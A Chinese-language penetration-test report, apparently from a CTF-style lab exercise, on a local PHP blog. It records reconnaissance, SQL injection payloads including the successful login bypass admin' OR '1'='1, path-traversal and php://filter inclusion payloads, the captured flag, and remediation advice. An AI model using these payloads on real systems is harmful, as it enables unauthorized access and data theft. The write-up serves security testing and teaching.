@@ -1,0 +1,530 @@
+# PHP Web 应用渗透测试执行报告
+
+## 1. 任务概述
+
+### 1.1 原始需求
+
+目标地址为 `http://127.0.0.1:32810/`。要求以 admin 身份登录，并获取 flag。交付标准为成功获取 admin 登录凭证或直接获得 flag 字符串，同时记录完整攻击路径与可复现证据。
+
+### 1.2 执行范围
+
+本次测试仅针对目标地址 `http://127.0.0.1:32810/` 及其可达路径，覆盖已发现端点包括：
+
+- `/`
+- `/admin.php`
+- `/styles.css`
+- `/images/`
+- `/images/` 目录下引用图片资源
+
+测试内容包括攻击面测绘、认证机制突破、信息泄露探测、目录遍历与文件包含测试、静态资源分析、登录后管理面板功能枚举以及最终证据整理。
+
+## 2. 总体执行计划
+
+根据任务要求，执行过程按以下顺序推进：
+
+1. 攻击面测绘与指纹识别：访问首页、管理登录页与样式文件，提取服务端版本、表单结构、隐藏入口与调试信息。
+2. 认证机制突破：针对 `/admin.php` 登录接口执行默认凭证枚举、SQL 注入认证绕过测试与认证逻辑缺陷探测。
+3. 源码与信息泄露探测：批量测试常见泄露路径、备份文件、版本控制文件、配置文件与环境变量文件。
+4. 目录遍历与文件包含测试：针对未知 GET 参数构造常见 LFI 与路径遍历 payload。
+5. 静态资源深度分析：检查 `/images/` 目录、图片文件响应头、Content-Type、目录列表与路径解析异常。
+6. 登录后深度测试：在获取认证态后访问管理入口，枚举可操作功能并检查 flag 相关线索。
+7. 漏洞与证据整理：汇总已确认漏洞、被证伪假设与最终 flag 输出。
+
+## 3. 攻击面测绘与指纹识别
+
+### 3.1 首页指纹分析
+
+目标首页响应确认如下：
+
+| 项目 | 观测结果 |
+|---|---|
+| Web 服务器 | `Apache/2.4.54 (Debian)` |
+| 后端语言 | `PHP/7.4.33` |
+| 页面类型 | 博客首页 |
+| 隐藏入口 | 页面底部存在 `/admin.php` 链接 |
+| GET 表单 | `<form action="" method="GET">` |
+| 参数名 | `category` |
+| 分类选项 | Nature、Tech、Cooking、Photography、Health、Secret |
+| 信息泄露 | PHP Notice 暴露 `/var/www/html/index.php` |
+| 错误信息 | `Undefined variable: category` in line 28 |
+
+关键结论：
+
+- 首页存在 `category` GET 参数，值得进行 SQL 注入与隐藏分类探测。
+- PHP Notice 暴露物理路径，说明应用错误信息未完全关闭，存在调试信息泄露。
+- 分类选项包含 `Secret`，需要进一步验证是否存在隐藏内容。
+
+### 3.2 admin.php 登录表单结构
+
+管理登录页响应确认如下：
+
+| 项目 | 观测结果 |
+|---|---|
+| URL | `/admin.php` |
+| 表单 action | `admin.php` |
+| 方法 | `POST` |
+| 字段 | `username`、`password` |
+| CSRF Token | 未检测到 |
+| 验证码 | 未检测到 |
+| Content-Type | `application/x-www-form-urlencoded` |
+| Session | 响应头包含 `PHPSESSID` |
+
+可复现请求模板：
+
+```http
+POST /admin.php HTTP/1.1
+Host: 127.0.0.1:32810
+Content-Type: application/x-www-form-urlencoded
+
+username=<value>&password=<value>
+```
+
+关键结论：
+
+- 登录表单结构简单且无 CSRF 防护，适合进行 SQL 注入绕过与凭证枚举测试。
+- 每次请求会创建 PHP session，因此 `Set-Cookie: PHPSESSID` 本身不能作为登录成功判据，需要结合响应体内容与响应长度差异进行判定。
+
+### 3.3 category 参数与 Secret 分类测试
+
+针对首页 `category` 参数执行以下测试：
+
+- `category=Nature`
+- `category=Secret`
+- `category=' OR 1=1-- `
+- `category=' AND 1=2-- `
+- `category=Nature' UNION SELECT 1,2,3,4-- `
+- `category=Nature' UNION SELECT 1,2,3,4,5-- `
+- `category=Nature' AND SLEEP(3)-- `
+
+观测结果：
+
+- 基线响应与多数测试响应长度一致，均为约 `5666 bytes`。
+- `Secret` 分类返回内容与其他分类一致，未返回隐藏文章或 flag。
+- `SLEEP(3)` 时间盲注未产生可观察延迟，响应时间约为毫秒级。
+
+结论：
+
+- 首页 `category` 参数未表现出 SQL 注入攻击面。
+- `Secret` 分类内容不能通过未认证 GET 请求直接获取。
+
+## 4. 认证机制突破
+
+### 4.1 默认凭证枚举
+
+针对 `/admin.php` 提交 5 组默认凭证：
+
+| 序号 | username | password | 结果 |
+|---|---|---|---|
+| 1 | admin | admin | FAIL |
+| 2 | admin | password | FAIL |
+| 3 | admin | 123456 | FAIL |
+| 4 | admin | admin123 | FAIL |
+| 5 | root | root | FAIL |
+
+响应特征：
+
+- 状态码：`200 OK`
+- 响应体长度：`702 bytes`
+- 响应包含：`Invalid username or password.`
+
+结论：
+
+- 默认凭证枚举路径未成功。
+- 目标不存在上述高频默认凭证组合。
+
+### 4.2 SQL 注入认证绕过
+
+#### 4.2.1 对照基线
+
+请求：
+
+```http
+POST /admin.php HTTP/1.1
+Host: 127.0.0.1:32810
+Content-Type: application/x-www-form-urlencoded
+
+username=admin&password=wrongpass
+```
+
+响应特征：
+
+- 状态码：`200 OK`
+- 响应体长度：`702 bytes`
+- 关键内容：`Invalid username or password.`
+
+该响应作为错误登录基线。
+
+#### 4.2.2 注释截断 payload
+
+请求：
+
+```http
+POST /admin.php HTTP/1.1
+Host: 127.0.0.1:32810
+Content-Type: application/x-www-form-urlencoded
+
+username=admin%27+OR+1%3D1--&password=anything
+```
+
+响应特征：
+
+- 状态码：`200 OK`
+- 响应体长度：`831 bytes`
+- 出现 PHP Notice：
+
+```text
+Notice: Trying to get property 'num_rows' of non-object in /var/www/html/admin.php on line 24
+```
+
+观测意义：
+
+- 响应长度与内容显著不同于基线。
+- PHP Notice 表明输入进入数据库查询结果处理逻辑。
+- 该 payload 未直接绕过成功，但证明 `username` 参数参与 SQL 查询或结果处理。
+
+#### 4.2.3 布尔恒真 payload
+
+请求：
+
+```http
+POST /admin.php HTTP/1.1
+Host: 127.0.0.1:32810
+Content-Type: application/x-www-form-urlencoded
+
+username=admin%27+OR+%271%27%3D%271&password=x
+```
+
+响应特征：
+
+- 状态码：`200 OK`
+- 响应体长度：`688 bytes`
+- 未出现 `Invalid username or password.`
+- 响应体首行直接泄露 flag：
+
+```text
+flag{c969819d-7a14-4c90-b85d-51eccd232580}
+```
+
+#### 4.2.4 正向与对照验证
+
+| 测试项 | username | password | 响应长度 | 关键现象 | 判定 |
+|---|---|---|---:|---|---|
+| 基线 | admin | wrongpass | 702 | Invalid username or password. | 错误响应 |
+| 注释截断 | admin' OR 1=1-- | anything | 831 | PHP Notice 泄露 admin.php line 24 | 输入进入查询逻辑 |
+| 恒真绕过 | admin' OR '1'='1 | x | 688 | 响应含 flag，无错误提示 | 绕过成功 |
+
+结论：
+
+- `/admin.php` 的 `username` 参数存在 SQL 注入认证绕过漏洞。
+- 攻击者无需知道真实密码，即可通过构造恒真条件触发认证后逻辑。
+- 认证绕过成功后响应直接泄露 flag。
+
+## 5. 源码与信息泄露探测
+
+### 5.1 常见泄露路径批量探测
+
+探测路径包括：
+
+- `/.git/HEAD`
+- `/.git/config`
+- `/phpinfo.php`
+- `/admin.php.bak`
+- `/admin.php.swp`
+- `/robots.txt`
+- `/.htaccess`
+- `/config.php`
+- `/database.php`
+- `/flag`
+- `/flag.txt`
+- `/.env`
+- `/backup.zip`
+- `/web.config`
+- `/index.php~`
+- `/phpmyadmin/`
+
+结果：
+
+| 路径 | 状态码 | 结果 |
+|---|---:|---|
+| 15 个常见泄露路径 | 404 | 未暴露内容 |
+| `/.htaccess` | 403 | Apache 默认拒绝访问，非有效泄露 |
+
+未发现：
+
+- Git 仓库内容
+- PHP 配置文件
+- 数据库连接串
+- `.env` 内容
+- `flag{...}` 模式
+- 备份文件
+
+结论：
+
+- 通过常见泄露路径直接读取 flag 或源码的路径未成功。
+
+### 5.2 目录遍历与文件包含测试
+
+针对未知 GET 参数执行以下 payload：
+
+- `?page=../../../etc/passwd`
+- `?file=../../../etc/passwd`
+- `?include=../../../etc/passwd`
+- `?path=../../../etc/passwd`
+- `?file=php://filter/convert.base64-encode/resource=admin.php`
+- `?include=/proc/self/environ`
+
+结果：
+
+- 所有响应与对应端点基线一致。
+- `/admin.php` 仍返回标准登录页。
+- `/` 仍返回完整博客页。
+- 未出现 `root:x:0:0`。
+- 未出现 base64 编码 PHP 源码。
+- 未出现 `FLAG=` 环境变量内容。
+
+结论：
+
+- 目标未表现出目录遍历或文件包含漏洞。
+- 应用对未知 GET 参数采取忽略处理。
+
+## 6. 静态资源与隐藏入口分析
+
+### 6.1 styles.css 审查
+
+`/styles.css` 内容分析结果：
+
+- 文件大小：约 `453 bytes`
+- 内容：仅包含基础布局样式
+- CSS 注释：未检测到
+- `url()` 引用：未检测到
+- data URI：未检测到
+- 自定义响应头：未检测到
+
+结论：
+
+- CSS 文件未隐藏 flag、路径、凭证或内部接口。
+
+### 6.2 images 目录分析
+
+对 `/images/` 访问结果：
+
+- 状态码：`200 OK`
+- 目录列表：开启
+- 可见文件：
+  - `morning-dew.jpg`
+  - `sunset.jpg`
+- 未出现隐藏文件如 `flag.txt`、`flag.php`、备份文件或脚本文件。
+
+路径解析测试：
+
+| 请求路径 | 状态码 | 结果 |
+|---|---:|---|
+| `/images/../admin.php` | 200 | 返回标准登录页，属于 Apache 正常路径归一化 |
+| `/images/../../etc/passwd` | 400 | Apache 拒绝超出 DocumentRoot |
+| `/images/flag.txt` | 404 | 不存在 |
+| `/images/flag.php` | 404 | 不存在 |
+| `/images/secret.php` | 404 | 不存在 |
+
+结论：
+
+- `/images/` 目录列表开启但未泄露敏感文件。
+- 未出现路径解析漏洞。
+
+### 6.3 图片资源探测
+
+对首页引用的 10 个图片文件进行 HTTP 响应分析：
+
+| 文件 | 状态码 | 说明 |
+|---|---:|---|
+| camera-lens.jpg | 404 | 不存在 |
+| forest.jpg | 404 | 不存在 |
+| french-baking.jpg | 404 | 不存在 |
+| mediterranean-diet.jpg | 404 | 不存在 |
+| morning-dew.jpg | 200 | 存在 |
+| robotics.jpg | 404 | 不存在 |
+| sunset.jpg | 200 | 存在 |
+| tech-trends.jpg | 404 | 不存在 |
+| urban-photography.jpg | 404 | 不存在 |
+| yoga.jpg | 404 | 不存在 |
+
+观测：
+
+- 仅 `morning-dew.jpg` 与 `sunset.jpg` 返回 200。
+- 存在两个返回文件的 Content-Type 为 `image/webp`。
+- 未发现 HTML/PHP 伪装、自定义线索头或隐藏注释。
+
+结论：
+
+- 图片资源未构成本次 flag 获取的有效攻击面。
+
+## 7. 登录后管理与 Flag 确认
+
+### 7.1 管理面板访问
+
+使用 SQL 注入绕过响应中获得的有效 session cookie：
+
+```http
+GET /admin.php HTTP/1.1
+Host: 127.0.0.1:32810
+Cookie: PHPSESSID=18a88d3eb5c16dba30d0d351258205ae
+```
+
+响应特征：
+
+- 状态码：`200 OK`
+- 响应体长度：`42 bytes`
+- 响应内容：
+
+```text
+flag{c969819d-7a14-4c90-b85d-51eccd232580}
+```
+
+### 7.2 管理功能枚举结果
+
+响应中未出现：
+
+- 管理后台 HTML 结构
+- 文章管理入口
+- 用户管理入口
+- 系统设置入口
+- 文件管理入口
+- 文件上传入口
+- 数据库管理入口
+
+结论：
+
+- `/admin.php` 在认证态下仅输出 flag 字符串。
+- 不存在可进一步枚举的传统管理面板页面。
+- Flag 通过 POST SQL 注入绕过与 GET session 访问两种方式均得到确认。
+
+## 8. 漏洞记录与证据链
+
+### 8.1 已确认漏洞
+
+| 项目 | 内容 |
+|---|---|
+| 目标 | `http://127.0.0.1:32810/admin.php` |
+| 漏洞类型 | SQL 注入认证绕过 |
+| 严重程度 | High |
+| 触发参数 | `username` POST 参数 |
+| 成功 payload | `admin' OR '1'='1` |
+| 影响 | 未授权攻击者可绕过管理员登录逻辑并读取敏感数据 |
+| 证据文件 | 已在会话中通过 cybersecurity-risk 工具落库 |
+
+### 8.2 关键 HTTP 证据
+
+#### 基线请求
+
+```http
+POST /admin.php HTTP/1.1
+Host: 127.0.0.1:32810
+Content-Type: application/x-www-form-urlencoded
+
+username=admin&password=wrongpass
+```
+
+#### 基线响应
+
+```http
+HTTP/1.1 200 OK
+Content-Length: 702
+```
+
+响应关键片段：
+
+```text
+Invalid username or password.
+```
+
+#### 注入请求
+
+```http
+POST /admin.php HTTP/1.1
+Host: 127.0.0.1:32810
+Content-Type: application/x-www-form-urlencoded
+
+username=admin%27+OR+%271%27%3D%271&password=x
+```
+
+#### 注入响应
+
+```http
+HTTP/1.1 200 OK
+Content-Length: 688
+```
+
+响应关键片段：
+
+```text
+flag{c969819d-7a14-4c90-b85d-51eccd232580}
+```
+
+### 8.3 可复现文件
+
+本次执行过程中保留了相关工具调用文件、结果摘要与时间线差异文件。关键资料目录位于：
+
+- `/home/djx/yakit-projects/aispace/3435_session_20261203_b1fdd`
+- `task_1-1-1_homepage_fingerprint/`
+- `task_1-1-2_admin_form_structure/`
+- `task_1-1-3_category参数sql注入与secr/`
+- `task_1-1-4_css_content_review/`
+- `task_1-2-1_default_credential_enum/`
+- `task_1-2-2_sqli_auth_bypass/`
+- `task_1-3-1_common_leak_paths/`
+- `task_1-3-2_path_traversal_lfi/`
+- `task_1-4-1_image_exif_stego/`
+- `task_1-4-2_images_dir_listing/`
+- `task_1-5-1_admin_panel_enum/`
+- `task_1-6_risk_output_summary/`
+
+## 9. 被证伪的假设
+
+| 假设 | 测试方法 | 结果 |
+|---|---|---|
+| 首页 `category` 参数存在 SQL 注入 | 10 种 payload，包含布尔、UNION、注释、时间盲注 | 证伪 |
+| `Secret` 分类可通过未认证 GET 获取隐藏内容 | 请求 `?category=Secret` | 证伪 |
+| 默认凭证可直接登录 | 5 组凭证 POST 测试 | 证伪 |
+| 存在常见源码或配置泄露路径 | 16 个路径批量探测 | 证伪 |
+| 存在目录遍历或文件包含 | 10 个路径参数 payload 测试 | 证伪 |
+| 静态图片隐藏 flag 或伪装文件 | 10 个图片资源响应头与大小分析 | 证伪 |
+| `/images/` 目录存在隐藏文件 | 目录列表与敏感路径探测 | 证伪 |
+
+## 10. 修复建议
+
+针对已确认的 SQL 注入认证绕过漏洞，建议采取以下修复措施：
+
+1. 对数据库查询使用参数化语句或预编译绑定，避免将用户输入直接拼接进 SQL。
+2. 登录密码校验逻辑不应通过字符串拼接 SQL 完成，应先查询用户记录，再在服务端使用安全哈希比较机制验证密码。
+3. 对 `username` 与 `password` 字段执行输入长度与字符集限制，并在服务端使用白名单校验。
+4. 关闭生产环境 PHP 错误回显，避免 `Notice`、`Warning`、堆栈与绝对路径泄露。
+5. 增加登录失败限速、账户锁定与审计日志，降低自动化注入与爆破风险。
+6. 对管理入口增加访问控制与会话有效性校验，避免仅依赖 SQL 查询结果判定认证通过。
+
+## 11. 最终结论
+
+本次渗透测试已完成。目标系统存在可利用的 SQL 注入认证绕过漏洞，攻击路径明确，证据链完整。
+
+最终获取的 flag 为：
+
+```text
+flag{c969819d-7a14-4c90-b85d-51eccd232580}
+```
+
+核心攻击路径为：
+
+```text
+首页探测
+  -> 发现 /admin.php 登录入口
+  -> 解析登录表单字段 username/password
+  -> 默认凭证枚举失败
+  -> username 字段布尔恒真 SQL 注入绕过成功
+  -> 响应泄露 flag
+  -> GET session 二次确认 flag
+```
+
+结论如下：
+
+- 主任务目标已达成。
+- Flag 已获取并经过两种请求方式交叉确认。
+- 已确认漏洞 1 个：`/admin.php` SQL 注入认证绕过。
+- 其余主要攻击面经测试未产生有效结果。
